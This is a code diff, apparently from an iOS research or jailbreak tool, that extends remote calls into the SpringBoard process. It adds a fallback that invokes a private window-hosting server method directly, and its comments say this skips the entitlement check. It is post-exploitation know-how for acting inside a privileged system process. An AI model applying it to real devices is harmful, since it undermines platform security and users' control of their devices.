@@ -83,6 +83,12 @@ static uint64_t gKRWHostedCtrl = 0;
 static unsigned int gKRWHostedContextId = 0;
 static unsigned int gKRWHostedContextId2 = 0;
 static int gKRWHostedCtrlPID = 0;
+// Fallback backend when the SpringBoardServices client class is unavailable
+// or its registration is not confirmed by the server: call SpringBoard's
+// SBAccessibilityWindowHostingControllerServer directly
+// (_beginHostingWindowWithContextID:atLevel: on main thread).
+static uint64_t gKRWHostedServerObj = 0;
+static BOOL gKRWHostedUseDirectServer = NO;
 
 // SpringBoard-owned test windows created by Test A (kept alive in SpringBoard
 // until Stop/cleanup hides and releases them on SpringBoard's main thread).
@@ -641,58 +647,131 @@ typedef struct {
     BOOL sceneValid;
 } KRECyanideHostedOpInfo;
 
-// Looks up a class in SpringBoard: r_class (objc_getClass via do_remote_call),
-// then explicit r_dlsym_call("objc_getClass"), then dlopen(SpringBoardServices)
-// + objc_getClass as the last resort. Every attempt is logged.
-static BOOL KRECyanideHostedLookupClass(const char *clsName, uint64_t *outCls) {
-    if (!clsName) return NO;
-    uint64_t cls = r_class(clsName);
-    BOOL callOK = r_last_call_ok() ? YES : NO;
-    KRECyanideMinimalLogLine([NSString stringWithFormat:
-        @"[hosted] class lookup r_class(\"%s\")=0x%llx call_ok=%d",
-        clsName, (unsigned long long)cls, callOK ? 1 : 0]);
-    if (cls) {
-        if (outCls) *outCls = cls;
-        return YES;
+static BOOL KRECyanideRemoteReadCString(uint64_t addr, char *out, size_t maxLen);
+
+static NSString *KRECyanideRemoteDlerror(void) {
+    uint64_t errPtr = r_dlsym_call(R_TIMEOUT, "dlerror", 0, 0, 0, 0, 0, 0, 0, 0);
+    BOOL ok = r_last_call_ok() ? YES : NO;
+    if (!ok || !errPtr) return @"none";
+    char buf[512] = {0};
+    if (!KRECyanideRemoteReadCString(errPtr, buf, sizeof(buf))) {
+        return @"(unreadable)";
     }
+    return [NSString stringWithUTF8String:buf] ?: @"(non-UTF8)";
+}
+
+static uint64_t KRECyanideLookupClassOnce(const char *clsName,
+                                           const char *phase) {
+    if (!clsName) return 0;
+    uint64_t cls = r_class(clsName);
+    BOOL ok = r_last_call_ok() ? YES : NO;
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[hosted] class lookup(%s) r_class(\"%s\")=0x%llx call_ok=%d",
+        phase ?: "?", clsName, (unsigned long long)cls, ok ? 1 : 0]);
+    if (cls) return cls;
 
     uint64_t nameBuf = r_alloc_str(clsName);
     if (nameBuf) {
         cls = r_dlsym_call(R_TIMEOUT, "objc_getClass", nameBuf,
                            0, 0, 0, 0, 0, 0, 0);
-        callOK = r_last_call_ok() ? YES : NO;
+        ok = r_last_call_ok() ? YES : NO;
         KRECyanideMinimalLogLine([NSString stringWithFormat:
-            @"[hosted] class lookup fallback r_dlsym_call(\"objc_getClass\", \"%s\")=0x%llx call_ok=%d",
-            clsName, (unsigned long long)cls, callOK ? 1 : 0]);
+            @"[hosted] class lookup(%s) r_dlsym_call(\"objc_getClass\", \"%s\")=0x%llx call_ok=%d",
+            phase ?: "?", clsName, (unsigned long long)cls, ok ? 1 : 0]);
         r_free(nameBuf);
+        if (cls) return cls;
     }
+
+    uint64_t ns = r_nsstr_retained(clsName);
+    if (ns) {
+        cls = r_dlsym_call(R_TIMEOUT, "NSClassFromString", ns,
+                           0, 0, 0, 0, 0, 0, 0);
+        ok = r_last_call_ok() ? YES : NO;
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[hosted] class lookup(%s) NSClassFromString(\"%s\")=0x%llx call_ok=%d",
+            phase ?: "?", clsName, (unsigned long long)cls, ok ? 1 : 0]);
+        r_release(ns);
+        if (cls) return cls;
+    }
+    return 0;
+}
+
+static void KRECyanideProbeHostingClasses(const char *phase) {
+    static const char *const candidates[] = {
+        "SBSAccessibilityWindowHostingController",
+        "SBSAccessibilityWindowHostingSpecification",
+        "SBAccessibilityWindowHostingController",
+        "SBAccessibilityWindowHostingControllerServer",
+        "SBAccessibilityWindowHostingSpecification",
+        "AXUIPassiveWindow",
+        "SBHUDWindow",
+        "UIWindow",
+    };
+    NSMutableString *line = [NSMutableString string];
+    for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++) {
+        uint64_t cls = r_class(candidates[i]);
+        if (line.length) [line appendString:@" "];
+        [line appendFormat:@"%s=0x%llx", candidates[i],
+                           (unsigned long long)cls];
+    }
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[hosted] class probe(%s): %@", phase ?: "?", line]);
+}
+
+// Looks up a class in SpringBoard: r_class / r_dlsym_call(objc_getClass) /
+// NSClassFromString; if ctrl-side SBSAccessibilityWindowHostingController is
+// not loaded (observed in c979bac device log: r_class=0x0 call_ok=1), tries
+// dlopen(SpringBoardServices) with RTLD_LAZY|RTLD_GLOBAL, RTLD_LAZY,
+// RTLD_NOW|RTLD_GLOBAL and RTLD_NOW, logging handle and dlerror for each,
+// then re-runs all class lookups and probes candidate class names.
+static BOOL KRECyanideHostedLookupClass(const char *clsName, uint64_t *outCls) {
+    if (!clsName) return NO;
+    uint64_t cls = KRECyanideLookupClassOnce(clsName, "pre-dlopen");
     if (cls) {
         if (outCls) *outCls = cls;
         return YES;
     }
+    KRECyanideProbeHostingClasses("pre-dlopen");
 
     const char *framework =
         "/System/Library/PrivateFrameworks/SpringBoardServices.framework/SpringBoardServices";
+    const int flagsList[] = {
+        0x101, /* RTLD_LAZY | RTLD_GLOBAL */
+        1,     /* RTLD_LAZY */
+        0x102, /* RTLD_NOW | RTLD_GLOBAL */
+        2,     /* RTLD_NOW */
+    };
+    uint64_t anyHandle = 0;
     uint64_t pathBuf = r_alloc_str(framework);
     if (pathBuf) {
-        uint64_t handle = r_dlsym_call(10, "dlopen", pathBuf,
-                                       2 /* RTLD_NOW */, 0, 0, 0, 0, 0, 0);
-        BOOL dlOK = r_last_call_ok() ? YES : NO;
-        KRECyanideMinimalLogLine([NSString stringWithFormat:
-            @"[hosted] class lookup fallback dlopen(SpringBoardServices)=0x%llx call_ok=%d",
-            (unsigned long long)handle, dlOK ? 1 : 0]);
+        for (size_t i = 0;
+             i < sizeof(flagsList) / sizeof(flagsList[0]); i++) {
+            int flags = flagsList[i];
+            uint64_t handle = r_dlsym_call(10, "dlopen", pathBuf,
+                                           (uint64_t)(uint32_t)flags,
+                                           0, 0, 0, 0, 0, 0);
+            BOOL dlOK = r_last_call_ok() ? YES : NO;
+            NSString *dlError = KRECyanideRemoteDlerror();
+            KRECyanideMinimalLogLine([NSString stringWithFormat:
+                @"[hosted] dlopen(%@, flags=0x%x) -> handle=0x%llx call_ok=%d dlerror=%@",
+                @(framework), flags, (unsigned long long)handle,
+                dlOK ? 1 : 0, dlError]);
+            if (handle) {
+                anyHandle = handle;
+                break;
+            }
+        }
         r_free(pathBuf);
+    } else {
+        KRECyanideMinimalLogLine(@"[hosted] dlopen skipped: could not allocate path string in SpringBoard");
     }
-    nameBuf = r_alloc_str(clsName);
-    if (nameBuf) {
-        cls = r_dlsym_call(R_TIMEOUT, "objc_getClass", nameBuf,
-                           0, 0, 0, 0, 0, 0, 0);
-        callOK = r_last_call_ok() ? YES : NO;
-        KRECyanideMinimalLogLine([NSString stringWithFormat:
-            @"[hosted] class lookup after dlopen r_dlsym_call(\"objc_getClass\", \"%s\")=0x%llx call_ok=%d",
-            clsName, (unsigned long long)cls, callOK ? 1 : 0]);
-        r_free(nameBuf);
+    if (!anyHandle) {
+        KRECyanideMinimalLogLine(@"[hosted] dlopen(SpringBoardServices) returned 0 for all flags; trying class lookup/direct server anyway");
     }
+
+    cls = KRECyanideLookupClassOnce(clsName,
+                                    anyHandle ? "post-dlopen" : "post-dlopen-failed");
+    KRECyanideProbeHostingClasses(anyHandle ? "post-dlopen" : "post-dlopen-failed");
     if (cls) {
         if (outCls) *outCls = cls;
         return YES;
@@ -1037,6 +1116,192 @@ static void KRECyanideInspectSpringBoardServer(unsigned int contextId,
             connMapCount, sceneCount, hasCtx ? 1 : 0, (unsigned long long)scene,
             sceneActive ? 1 : 0, sceneValid ? 1 : 0];
     }
+}
+
+static uint64_t KRECyanideSpringBoardAppObject(void) {
+    uint64_t appCls = r_class("UIApplication");
+    uint64_t app = r_is_objc_ptr(appCls) ?
+        r_msg2_main(appCls, "sharedApplication", 0, 0, 0, 0) : 0;
+    if (!r_is_objc_ptr(app) && r_is_objc_ptr(appCls)) {
+        app = r_msg2(appCls, "sharedApplication", 0, 0, 0, 0);
+    }
+    return r_is_objc_ptr(app) ? app : 0;
+}
+
+static NSString *KRECyanideRemoteClassName(uint64_t obj) {
+    if (!r_is_objc_ptr(obj)) return @"?";
+    uint64_t cls = r_dlsym_call(R_TIMEOUT, "object_getClass", obj,
+                                0, 0, 0, 0, 0, 0, 0);
+    if (!(r_last_call_ok() ? YES : NO) || !r_is_objc_ptr(cls)) return @"?";
+    uint64_t namePtr = r_dlsym_call(R_TIMEOUT, "class_getName", cls,
+                                    0, 0, 0, 0, 0, 0, 0);
+    char buf[160] = {0};
+    if ((r_last_call_ok() ? YES : NO) && namePtr &&
+        KRECyanideRemoteReadCString(namePtr, buf, sizeof(buf))) {
+        return [NSString stringWithUTF8String:buf] ?: @"?";
+    }
+    return @"?";
+}
+
+// SpringBoard's hosting server lives in the SpringBoard process itself as an
+// ivar on the SpringBoard UIApplication singleton. Returns 0 if not found.
+static uint64_t KRECyanideSpringBoardServerObject(NSString **ivarNameOut,
+                                                   NSString **allIvarsOut,
+                                                   NSString **classNameOut) {
+    if (ivarNameOut) *ivarNameOut = @"";
+    if (allIvarsOut) *allIvarsOut = @"";
+    if (classNameOut) *classNameOut = @"?";
+    uint64_t app = KRECyanideSpringBoardAppObject();
+    if (!r_is_objc_ptr(app)) return 0;
+    NSString *name = nil;
+    NSString *all = nil;
+    uint64_t server = KRECyanideRemoteObjectIvar(app,
+        "_accessibilityWindowHostingController", "ccessibilityWindowHosting",
+        &name, &all);
+    if (!server) {
+        server = KRECyanideRemoteObjectIvar(app,
+            "_accessibilityWindowHostingController", "Hosting", &name, &all);
+    }
+    if (ivarNameOut) *ivarNameOut = name ?: @"";
+    if (allIvarsOut) *allIvarsOut = all ?: @"";
+    if (r_is_objc_ptr(server) && classNameOut) {
+        *classNameOut = KRECyanideRemoteClassName(server);
+    }
+    return r_is_objc_ptr(server) ? server : 0;
+}
+
+// Fallback registration when the SpringBoardServices client wrapper is not
+// loadable (c979bac device log: r_class("SBSAccessibilityWindowHostingController")
+// = 0x0) or the client-side call did not produce a server scene. Calls the
+// existing server object's private method on SpringBoard's main thread:
+//   -[SBAccessibilityWindowHostingControllerServer
+//       _beginHostingWindowWithContextID:(unsigned int)ctx atLevel:(double)level]
+// (same logic as the iOS 18.2 implementation: create FBScene + attach
+// initWithCAContextID:level:). No BSServiceConnection / entitlement check is
+// involved because we are already inside SpringBoard.
+static BOOL KRECyanideDirectServerRegister(unsigned int contextId,
+                                           double level,
+                                           KRECyanideHostedOpInfo *info,
+                                           NSString **detailOut) {
+    NSString *ivarName = nil, *allIvars = nil, *className = nil;
+    uint64_t server = KRECyanideSpringBoardServerObject(&ivarName, &allIvars,
+                                                        &className);
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[hosted] direct-server lookup server=0x%llx class=%@ ivar=%@ app_ivars=[%@]",
+        (unsigned long long)server, className ?: @"?", ivarName, allIvars]);
+    if (!r_is_objc_ptr(server)) {
+        if (detailOut) *detailOut = @"direct-server unavailable (hosting server object nil)";
+        return NO;
+    }
+    BOOL respondsBegin = r_responds(server,
+        "_beginHostingWindowWithContextID:atLevel:") ? YES : NO;
+    BOOL respondsEnd = r_responds(server,
+        "_endHostingWindowWithContextID:") ? YES : NO;
+    BOOL respondsRegister = r_responds(server,
+        "registerWindowWithContextID:atLevel:") ? YES : NO;
+    BOOL respondsUnregister = r_responds(server,
+        "unregisterWindowWithContextID:") ? YES : NO;
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[hosted] direct-server responds _beginHostingWindowWithContextID:atLevel:=%d _endHostingWindowWithContextID:=%d register=%d unregister=%d",
+        respondsBegin ? 1 : 0, respondsEnd ? 1 : 0,
+        respondsRegister ? 1 : 0, respondsUnregister ? 1 : 0]);
+    if (!respondsBegin) {
+        if (detailOut) {
+            *detailOut = [NSString stringWithFormat:
+                @"server=0x%llx class=%@ does not respond to _beginHostingWindowWithContextID:atLevel:",
+                (unsigned long long)server, className ?: @"?"];
+        }
+        return NO;
+    }
+
+    {
+        NSMutableString *pre = [NSMutableString string];
+        KRECyanideInspectSpringBoardServer(contextId, NULL, pre);
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[hosted] direct-server pre-state ctx=0x%08x %@", contextId, pre]);
+    }
+
+    uint32_t ctxArg = contextId;
+    double levelArg = level;
+    (void)r_msg2_main_raw(server, "_beginHostingWindowWithContextID:atLevel:",
+                          &ctxArg, sizeof(ctxArg),
+                          &levelArg, sizeof(levelArg),
+                          NULL, 0, NULL, 0);
+    BOOL mainOK = r_last_main_ok() ? YES : NO;
+    BOOL mainSent = r_last_main_sent() ? YES : NO;
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[hosted] direct-server call _beginHostingWindowWithContextID:atLevel: ctx=0x%08x level=%.1f main_ok=%d main_sent=%d",
+        contextId, level, mainOK ? 1 : 0, mainSent ? 1 : 0]);
+
+    usleep(300000);
+    NSMutableString *verify = [NSMutableString string];
+    KRECyanideInspectSpringBoardServer(contextId, info, verify);
+    if (info) {
+        info->registerOK = mainOK ? YES : NO;
+        info->invokeOK = mainOK ? YES : NO;
+        info->invokeMainOK = mainOK ? YES : NO;
+        info->invokeMainSent = mainSent ? YES : NO;
+        info->serverPtr = server;
+        info->unregisterSupported = respondsEnd ? YES : NO;
+    }
+    BOOL ok = mainOK ? YES : NO;
+    if (ok) {
+        gKRWHostedServerObj = server;
+        gKRWHostedUseDirectServer = YES;
+        gKRWHostedCtrlPID = remote_call_current_pid();
+        gKRWHostedContextId = contextId;
+    }
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[hosted] direct-server result ok=%d ctx=0x%08x srv_has_ctx=%d scene=0x%llx scene_active=%d scene_valid=%d verify=%@",
+        ok ? 1 : 0, contextId,
+        info ? (info->serverHasContext ? 1 : 0) : -1,
+        info ? (unsigned long long)info->scenePtr : 0ULL,
+        info ? (info->sceneActive ? 1 : 0) : -1,
+        info ? (info->sceneValid ? 1 : 0) : -1, verify]);
+    if (detailOut) {
+        *detailOut = [NSString stringWithFormat:
+            @"direct_server=1 server=0x%llx class=%@ responds_begin=%d responds_end=%d main_ok=%d main_sent=%d srv_has_ctx=%d scene=0x%llx scene_active=%d scene_valid=%d",
+            (unsigned long long)server, className ?: @"?",
+            respondsBegin ? 1 : 0, respondsEnd ? 1 : 0,
+            mainOK ? 1 : 0, mainSent ? 1 : 0,
+            info ? (info->serverHasContext ? 1 : 0) : -1,
+            info ? (unsigned long long)info->scenePtr : 0ULL,
+            info ? (info->sceneActive ? 1 : 0) : -1,
+            info ? (info->sceneValid ? 1 : 0) : -1];
+    }
+    return ok;
+}
+
+static BOOL KRECyanideDirectServerEnd(unsigned int contextId,
+                                      const char *label) {
+    if (!gKRWHostedUseDirectServer || !r_is_objc_ptr(gKRWHostedServerObj)) {
+        return NO;
+    }
+    if (gKRWHostedCtrlPID > 1 &&
+        remote_call_current_pid() != gKRWHostedCtrlPID) {
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[hosted] direct-server end(%s) skipped: stored pid=%d != current remote pid=%d",
+            label ?: "?", gKRWHostedCtrlPID, remote_call_current_pid()]);
+        return NO;
+    }
+    BOOL responds = r_responds(gKRWHostedServerObj,
+        "_endHostingWindowWithContextID:") ? YES : NO;
+    if (!responds) {
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[hosted] direct-server end(%s): server=0x%llx does not respond to _endHostingWindowWithContextID:",
+            label ?: "?", (unsigned long long)gKRWHostedServerObj]);
+        return NO;
+    }
+    uint32_t ctxArg = contextId;
+    (void)r_msg2_main_raw(gKRWHostedServerObj,
+                          "_endHostingWindowWithContextID:",
+                          &ctxArg, sizeof(ctxArg),
+                          NULL, 0, NULL, 0, NULL, 0);
+    BOOL ok = r_last_main_ok() ? YES : NO;
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[hosted] direct-server end(%s) _endHostingWindowWithContextID(0x%08x) main_ok=%d",
+        label ?: "?", contextId, ok ? 1 : 0]);
+    return ok;
 }
 
 // Invokes registerWindowWithContextID:atLevel: on a SpringBoard-side
@@ -1384,7 +1649,11 @@ static void KRECyanideRunHostedRegisterOp(unsigned int contextId,
     uint64_t ctrl = 0;
     BOOL clsFound = NO, allocOK = NO, initOK = NO;
     BOOL respondsRegister = NO, respondsUnregister = NO;
+    BOOL clientPathOK = NO;
+    BOOL directPathOK = NO;
     BOOL ok = NO;
+    NSString *clientDetail = nil;
+    NSString *directDetail = nil;
     NSString *detail = nil;
     NSString *failReason = nil;
 
@@ -1397,64 +1666,118 @@ static void KRECyanideRunHostedRegisterOp(unsigned int contextId,
         "SBSAccessibilityWindowHostingController", &ctrlCls);
     if (info) info->ctrlCls = ctrlCls;
     if (!clsFound) {
-        failReason = @"SBSAccessibilityWindowHostingController not found in SpringBoard";
-        goto finish;
-    }
-
-    {
-        uint64_t alloc = r_msg2(ctrlCls, "alloc", 0, 0, 0, 0);
-        BOOL allocCallOK = r_last_call_ok() ? YES : NO;
-        allocOK = (alloc != 0) && allocCallOK;
-        KRECyanideMinimalLogLine([NSString stringWithFormat:
-            @"[hosted] op step2 ctrl_cls=0x%llx alloc=0x%llx call_ok=%d",
-            (unsigned long long)ctrlCls, (unsigned long long)alloc,
-            allocCallOK ? 1 : 0]);
-        if (alloc) {
-            ctrl = r_msg2(alloc, "init", 0, 0, 0, 0);
-            initOK = (ctrl != 0) && r_last_call_ok();
+        KRECyanideMinimalLogLine(@"[hosted] client path skipped: SBSAccessibilityWindowHostingController class not found in SpringBoard (will try direct-server fallback)");
+    } else {
+        {
+            uint64_t alloc = r_msg2(ctrlCls, "alloc", 0, 0, 0, 0);
+            BOOL allocCallOK = r_last_call_ok() ? YES : NO;
+            allocOK = (alloc != 0) && allocCallOK;
             KRECyanideMinimalLogLine([NSString stringWithFormat:
-                @"[hosted] op step3 ctrl=0x%llx init_ok=%d (leaked +1 on purpose: controller stays alive in SpringBoard so the registration persists after the session stops)",
-                (unsigned long long)ctrl, initOK ? 1 : 0]);
+                @"[hosted] op step2 ctrl_cls=0x%llx alloc=0x%llx call_ok=%d",
+                (unsigned long long)ctrlCls, (unsigned long long)alloc,
+                allocCallOK ? 1 : 0]);
+            if (alloc) {
+                ctrl = r_msg2(alloc, "init", 0, 0, 0, 0);
+                initOK = (ctrl != 0) && r_last_call_ok();
+                KRECyanideMinimalLogLine([NSString stringWithFormat:
+                    @"[hosted] op step3 ctrl=0x%llx init_ok=%d (leaked +1 on purpose: controller stays alive in SpringBoard so the registration persists after the session stops)",
+                    (unsigned long long)ctrl, initOK ? 1 : 0]);
+            }
+        }
+        if (info) info->ctrl = ctrl;
+        if (!allocOK || !initOK) {
+            KRECyanideMinimalLogLine(@"[hosted] client path unavailable: SBSAccessibilityWindowHostingController alloc/init failed (will try direct-server fallback)");
+        } else {
+            respondsRegister = r_responds(ctrl, "registerWindowWithContextID:atLevel:") ? YES : NO;
+            respondsUnregister = r_responds(ctrl, "unregisterWindowWithContextID:") ? YES : NO;
+            if (info) info->unregisterSupported = respondsUnregister;
+            KRECyanideMinimalLogLine([NSString stringWithFormat:
+                @"[hosted] op step4 responds registerWindowWithContextID:atLevel:=%d unregisterWindowWithContextID:=%d",
+                respondsRegister ? 1 : 0, respondsUnregister ? 1 : 0]);
+            if (respondsRegister) {
+                clientPathOK = KRECyanideRegisterContext(ctrl, contextId, level,
+                                                         info, &clientDetail);
+                KRECyanideMinimalLogLine([NSString stringWithFormat:
+                    @"[hosted] client path result ok=%d server_has_ctx=%d client_has_ctx=%d",
+                    clientPathOK ? 1 : 0,
+                    info ? (info->serverHasContext ? 1 : 0) : -1,
+                    info ? (info->clientHasContext ? 1 : 0) : -1]);
+            } else {
+                KRECyanideMinimalLogLine(@"[hosted] client path unavailable: controller does not respond to registerWindowWithContextID:atLevel:");
+            }
         }
     }
-    if (info) info->ctrl = ctrl;
-    if (!allocOK || !initOK) {
-        failReason = @"alloc/init of SBSAccessibilityWindowHostingController failed";
-        goto finish;
+
+    ok = clientPathOK;
+    detail = clientDetail;
+
+    // If the client class was missing/failed, or the client call did not
+    // produce a confirmed server scene, try the direct server method on
+    // SpringBoard's main thread (no BSServiceConnection / client class needed).
+    if (!ok || !(info && info->serverHasContext)) {
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[hosted] trying direct-server fallback (client_ok=%d server_has_ctx=%d client_has_ctx=%d)",
+            clientPathOK ? 1 : 0,
+            info ? (info->serverHasContext ? 1 : 0) : -1,
+            info ? (info->clientHasContext ? 1 : 0) : -1]);
+        KRECyanideHostedOpInfo directInfo;
+        memset(&directInfo, 0, sizeof(directInfo));
+        directPathOK = KRECyanideDirectServerRegister(contextId, level,
+                                                      &directInfo,
+                                                      &directDetail);
+        if (directPathOK) {
+            if (info) {
+                BOOL clientHas = info->clientHasContext;
+                long clientCount = info->clientDictCount;
+                uint64_t clientConn = info->clientConnection;
+                *info = directInfo;
+                info->ctrlCls = ctrlCls;
+                info->clsFound = clsFound;
+                info->ctrl = ctrl;
+                info->clientHasContext = clientHas;
+                info->clientDictCount = clientCount;
+                info->clientConnection = clientConn;
+            }
+            gKRWHostedCtrl = ctrl;
+            gKRWHostedContextId = contextId;
+            gKRWHostedCtrlPID = remote_call_current_pid();
+            ok = YES;
+        }
     }
 
-    respondsRegister = r_responds(ctrl, "registerWindowWithContextID:atLevel:") ? YES : NO;
-    respondsUnregister = r_responds(ctrl, "unregisterWindowWithContextID:") ? YES : NO;
-    if (info) info->unregisterSupported = respondsUnregister;
-    KRECyanideMinimalLogLine([NSString stringWithFormat:
-        @"[hosted] op step4 responds registerWindowWithContextID:atLevel:=%d unregisterWindowWithContextID:=%d",
-        respondsRegister ? 1 : 0, respondsUnregister ? 1 : 0]);
-    if (!respondsRegister) {
-        failReason = @"controller does not respond to registerWindowWithContextID:atLevel:";
-        goto finish;
+    if (clientDetail.length && directDetail.length) {
+        detail = [NSString stringWithFormat:@"client{%@} direct{%@}",
+                  clientDetail, directDetail];
+    } else if (directDetail.length) {
+        detail = directDetail;
+    } else if (clientDetail.length) {
+        detail = clientDetail;
     }
-
-    ok = KRECyanideRegisterContext(ctrl, contextId, level, info, &detail);
+    if (!detail.length) {
+        if (!clsFound) {
+            failReason = @"SBSAccessibilityWindowHostingController not found and direct-server fallback failed";
+        } else {
+            failReason = @"hosted registration failed (client and direct-server fallback)";
+        }
+        detail = [NSString stringWithFormat:
+            @"ctx=0x%08x cls_found=%d ctrl_cls=0x%llx ctrl=0x%llx registered=0 reason=%@",
+            contextId, clsFound ? 1 : 0, (unsigned long long)ctrlCls,
+            (unsigned long long)ctrl, failReason ?: @"unknown"];
+    } else if (!ok) {
+        detail = [detail stringByAppendingFormat:@" registered=0 reason=%@",
+                  failReason ?: (clsFound ? @"client and direct-server registration failed" : @"class missing and direct-server fallback failed")];
+    }
     if (ok) {
         gKRWHostedCtrl = ctrl;
         gKRWHostedContextId = contextId;
         gKRWHostedCtrlPID = remote_call_current_pid();
     }
-    if (detailOut) *detailOut = detail;
-    if (okOut) *okOut = ok;
-    return;
-
-finish:;
-    if (!failReason.length) failReason = @"hosted registration failed";
-    detail = [NSString stringWithFormat:
-        @"ctx=0x%08x cls_found=%d ctrl_cls=0x%llx ctrl=0x%llx registered=0 reason=%@",
-        contextId, clsFound ? 1 : 0, (unsigned long long)ctrlCls,
-        (unsigned long long)ctrl, failReason];
     KRECyanideMinimalLogLine([NSString stringWithFormat:
-        @"[hosted] op result ok=0 detail=%@", detail]);
-    if (okOut) *okOut = NO;
+        @"[hosted] op result ok=%d detail=%@", ok ? 1 : 0, detail]);
+    if (okOut) *okOut = ok;
     if (detailOut) *detailOut = detail;
 }
+
 // ---------------------------------------------------------------------------
 // Test A: SpringBoard-owned UIWindow(s) + registration via the same path
 // ---------------------------------------------------------------------------
@@ -1538,6 +1861,7 @@ static void KRECyanideRunSpringBoardWindowOp(BOOL *okOut, NSString **detailOut) 
     BOOL clsFound = NO, allocOK = NO, initOK = NO;
     BOOL respondsRegister = NO, respondsUnregister = NO;
     BOOL reg1 = NO, reg2 = NO;
+    BOOL directUsed = NO;
     KRECyanideHostedOpInfo info1, info2;
     memset(&info1, 0, sizeof(info1));
     memset(&info2, 0, sizeof(info2));
@@ -1687,10 +2011,8 @@ static void KRECyanideRunSpringBoardWindowOp(BOOL *okOut, NSString **detailOut) 
     clsFound = KRECyanideHostedLookupClass(
         "SBSAccessibilityWindowHostingController", &ctrlCls);
     if (!clsFound) {
-        failReason = @"SBSAccessibilityWindowHostingController not found in SpringBoard";
-        goto finish;
-    }
-    {
+        KRECyanideMinimalLogLine(@"[hosted] testA client path skipped: SBSAccessibilityWindowHostingController class not found in SpringBoard (will try direct-server fallback)");
+    } else {
         uint64_t alloc = r_msg2(ctrlCls, "alloc", 0, 0, 0, 0);
         BOOL allocCallOK = r_last_call_ok() ? YES : NO;
         allocOK = r_is_objc_ptr(alloc) && allocCallOK;
@@ -1702,26 +2024,62 @@ static void KRECyanideRunSpringBoardWindowOp(BOOL *okOut, NSString **detailOut) 
             @"[hosted] testA step3 ctrl_cls=0x%llx alloc=0x%llx alloc_ok=%d ctrl=0x%llx init_ok=%d",
             (unsigned long long)ctrlCls, (unsigned long long)alloc,
             allocOK ? 1 : 0, (unsigned long long)ctrl, initOK ? 1 : 0]);
-    }
-    if (!initOK) {
-        failReason = @"SBSAccessibilityWindowHostingController alloc/init failed";
-        goto finish;
-    }
-    respondsRegister = r_responds(ctrl, "registerWindowWithContextID:atLevel:") ? YES : NO;
-    respondsUnregister = r_responds(ctrl, "unregisterWindowWithContextID:") ? YES : NO;
-    KRECyanideMinimalLogLine([NSString stringWithFormat:
-        @"[hosted] testA step3b responds register=%d unregister=%d",
-        respondsRegister ? 1 : 0, respondsUnregister ? 1 : 0]);
-    if (!respondsRegister) {
-        failReason = @"controller does not respond to registerWindowWithContextID:atLevel:";
-        goto finish;
+        if (!allocOK || !initOK) {
+            KRECyanideMinimalLogLine(@"[hosted] testA client path unavailable: SBSAccessibilityWindowHostingController alloc/init failed (will try direct-server fallback)");
+        } else {
+            respondsRegister = r_responds(ctrl, "registerWindowWithContextID:atLevel:") ? YES : NO;
+            respondsUnregister = r_responds(ctrl, "unregisterWindowWithContextID:") ? YES : NO;
+            KRECyanideMinimalLogLine([NSString stringWithFormat:
+                @"[hosted] testA step3b responds register=%d unregister=%d",
+                respondsRegister ? 1 : 0, respondsUnregister ? 1 : 0]);
+            if (respondsRegister) {
+                if (ctx1) {
+                    reg1 = KRECyanideRegisterContext(ctrl, ctx1, level1, &info1, &detail1);
+                }
+                if (ctx2) {
+                    reg2 = KRECyanideRegisterContext(ctrl, ctx2, level2, &info2, &detail2);
+                }
+            }
+        }
     }
 
-    if (ctx1) {
-        reg1 = KRECyanideRegisterContext(ctrl, ctx1, level1, &info1, &detail1);
+    if (ctx1 && (!reg1 || !info1.serverHasContext)) {
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[hosted] testA direct-server fallback for A1 ctx=0x%08x (client_reg=%d server_has_ctx=%d)",
+            ctx1, reg1 ? 1 : 0, info1.serverHasContext ? 1 : 0]);
+        KRECyanideHostedOpInfo directInfo;
+        memset(&directInfo, 0, sizeof(directInfo));
+        if (KRECyanideDirectServerRegister(ctx1, level1, &directInfo,
+                                           NULL)) {
+            BOOL clientHas = info1.clientHasContext;
+            long clientCount = info1.clientDictCount;
+            uint64_t clientConn = info1.clientConnection;
+            info1 = directInfo;
+            info1.clientHasContext = clientHas;
+            info1.clientDictCount = clientCount;
+            info1.clientConnection = clientConn;
+            reg1 = YES;
+            directUsed = YES;
+        }
     }
-    if (ctx2) {
-        reg2 = KRECyanideRegisterContext(ctrl, ctx2, level2, &info2, &detail2);
+    if (ctx2 && (!reg2 || !info2.serverHasContext)) {
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[hosted] testA direct-server fallback for A2 ctx=0x%08x (client_reg=%d server_has_ctx=%d)",
+            ctx2, reg2 ? 1 : 0, info2.serverHasContext ? 1 : 0]);
+        KRECyanideHostedOpInfo directInfo;
+        memset(&directInfo, 0, sizeof(directInfo));
+        if (KRECyanideDirectServerRegister(ctx2, level2, &directInfo,
+                                           NULL)) {
+            BOOL clientHas = info2.clientHasContext;
+            long clientCount = info2.clientDictCount;
+            uint64_t clientConn = info2.clientConnection;
+            info2 = directInfo;
+            info2.clientHasContext = clientHas;
+            info2.clientDictCount = clientCount;
+            info2.clientConnection = clientConn;
+            reg2 = YES;
+            directUsed = YES;
+        }
     }
 
     gKRWHostedCtrl = ctrl;
@@ -1748,8 +2106,9 @@ static void KRECyanideRunSpringBoardWindowOp(BOOL *okOut, NSString **detailOut) 
     gKRWSBInfo2ScenePtr = info2.scenePtr;
     gKRWSBInfo2SceneActive = info2.sceneActive;
     gKRWSBInfo2SceneValid = info2.sceneValid;
-    ok = allocOK && initOK && (ctx1 != 0) && reg1 &&
-         (ctx2 == 0 || reg2);
+    ok = (ctx1 != 0) && reg1 && (ctx2 == 0 || reg2) &&
+         (directUsed ||
+          (clsFound && allocOK && initOK && respondsRegister));
     if (!ok) {
         failReason = ctx1 ? @"A1 context registered but A2 registration failed" :
